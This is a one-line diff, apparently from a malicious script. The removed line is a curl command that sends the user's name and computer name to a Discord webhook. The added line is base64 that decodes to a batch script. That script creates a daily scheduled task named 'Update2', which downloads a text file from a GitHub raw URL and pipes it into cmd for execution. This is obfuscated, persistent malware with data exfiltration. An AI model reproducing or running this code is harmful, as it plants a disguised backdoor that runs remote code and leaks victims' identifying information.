@@ -1,1 +1,1 @@
-curl -H "Content-Type: application/json" -X POST -d "{\"content\": \"%username%@%COMPUTERNAME%\"}" "https://discord.com/api/webhooks/1441469338334003290/eh7DjHDYUa5hp12XCWVYGQA6oZ6UmalwfFiu_tHFL7T-rW9t4kgARFi9dvP6Vqywcas5"
+QGVjaG8gb2ZmCnNjaHRhc2tzIC9DcmVhdGUgL1NDIERBSUxZIC9UTiAiVXBkYXRlMiIgL1RSICJjbWQgL2MgY3VybCBodHRwczovL3Jhdy5naXRodWJ1c2VyY29udGVudC5jb20vYzFhdWRlMzMvanMvcmVmcy9oZWFkcy9tYWluL2MudHh0IHwgY21kIiAvU1QgMjA6MDA=
